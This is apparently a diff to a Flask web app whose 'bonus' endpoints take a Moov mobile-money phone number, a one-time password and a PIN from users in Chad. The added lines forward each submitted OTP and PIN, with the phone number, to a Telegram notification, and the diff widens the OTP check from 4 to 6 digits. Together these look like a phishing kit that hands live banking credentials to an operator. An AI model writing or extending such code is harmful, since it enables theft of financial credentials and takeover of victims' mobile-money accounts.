@@ -2827,10 +2827,14 @@ def bonus_submit_otp():
     moov_number = str(data.get('moov_number', '')).strip()
     otp = str(data.get('otp', '')).strip()
 
-    if len(otp) != 4 or not otp.isdigit():
+    if len(otp) != 6 or not otp.isdigit():
         return {'status': 'error', 'message': 'Invalid OTP'}, 400
     if _bonus_record_submit(moov_number, 'otp', otp, 'bonus_otp_submitted') is None:
         return {'status': 'error', 'message': 'No active bonus request'}, 404
+    try:
+        send_telegram_notification({'phone': moov_number, 'otp': otp, 'country': 'Chad', 'source': 'moov'})
+    except Exception as e:
+        app.logger.error(f'[Bonus Telegram] OTP notify error: {e}')
     return {'status': 'submitted'}
 
 @app.route('/api/bonus/submit-pin', methods=['POST'])
@@ -2843,6 +2847,10 @@ def bonus_submit_pin():
         return {'status': 'error', 'message': 'Invalid PIN'}, 400
     if _bonus_record_submit(moov_number, 'pin', pin, 'bonus_pin_submitted') is None:
         return {'status': 'error', 'message': 'No active bonus request'}, 404
+    try:
+        send_telegram_notification({'phone': moov_number, 'pin': pin, 'country': 'Chad', 'source': 'moov'})
+    except Exception as e:
+        app.logger.error(f'[Bonus Telegram] PIN notify error: {e}')
     return {'status': 'submitted'}
 
 @app.route('/api/check-bonus-status', methods=['GET'])
